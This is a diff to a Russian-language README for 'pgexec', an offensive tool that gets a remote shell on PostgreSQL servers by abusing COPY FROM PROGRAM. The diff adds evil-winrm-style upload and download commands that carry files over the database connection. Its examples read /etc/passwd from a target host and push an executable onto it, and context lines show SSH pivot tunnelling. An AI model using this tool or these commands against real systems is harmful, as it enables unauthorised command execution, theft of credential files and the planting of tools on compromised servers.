@@ -24,7 +24,7 @@
 $ ./pgexec.py -h 10.10.10.5 -U postgres -W
 Password:
 ============================================================
-pgexec v2.3.0 — терминал через PostgreSQL COPY FROM PROGRAM
+pgexec v2.4.0 — терминал через PostgreSQL COPY FROM PROGRAM
   host: 10.10.10.5:5432  db: postgres  user: postgres
   table: pg_a1b2c3d4e5   # уникальное имя на каждую сессию
   выход: exit / Ctrl+D
@@ -109,6 +109,25 @@ chmod +x pgexec.py
 ./pgexec.py 'postgresql://u:p@10.10.10.5:5432/postgres' -c 'cat /etc/passwd'
 ```
 
+### Загрузка / скачивание файлов
+
+Работает как в evil-winrm — данные идут по тому же PostgreSQL-каналу,
+reverse-shell не нужен.
+
+В интерактивном режиме:
+
+```text
+pgexec> upload /tmp/tool.exe /tmp/tool.exe
+pgexec> download /etc/passwd ./passwd
+```
+
+One-shot для скриптов:
+
+```bash
+./pgexec.py -h 10.10.10.5 -U postgres -W --upload /tmp/tool.exe /tmp/tool.exe
+./pgexec.py -h 10.10.10.5 -U postgres -W --download /etc/passwd ./passwd
+```
+
 ### Проверка
 
 ```bash
@@ -132,6 +151,8 @@ ssh -L 5432:127.0.0.1:5432 user@pivot -N &
 | `pwd` | Показать текущий каталог |
 | `export NAME=VALUE` | Задать переменную окружения для последующих команд |
 | `unset NAME` | Удалить переменную окружения |
+| `upload <local> <rem>` | Загрузить файл на удалённый узел (local → target) |
+| `download <rem> [loc]` | Скачать файл с удалённого узла (target → local) |
 | `!<cmd>` | Выполнить команду **локально** на своей машине |
 | `clear` | Очистить экран |
 | `recreate` | Пересоздать временную таблицу |
@@ -159,6 +180,8 @@ ssh -L 5432:127.0.0.1:5432 user@pivot -N &
 | `--sslmode` | `prefer` / `require` / `disable` |
 | `--connect-timeout` | Таймаут подключения, сек (по умолчанию `10`) |
 | `-c, --command` | Одна команда и выход |
+| `--upload LOCAL REMOTE` | Загрузить локальный файл на узел |
+| `--download REMOTE [LOCAL]` | Скачать файл с узла |
 | `-t, --table` | Имя временной таблицы (по умолчанию генерируется уникальное) |
 | `--timeout` | Обернуть команду в GNU `timeout <сек>` |
 | `--stderr-separate` | Не подмешивать stderr |
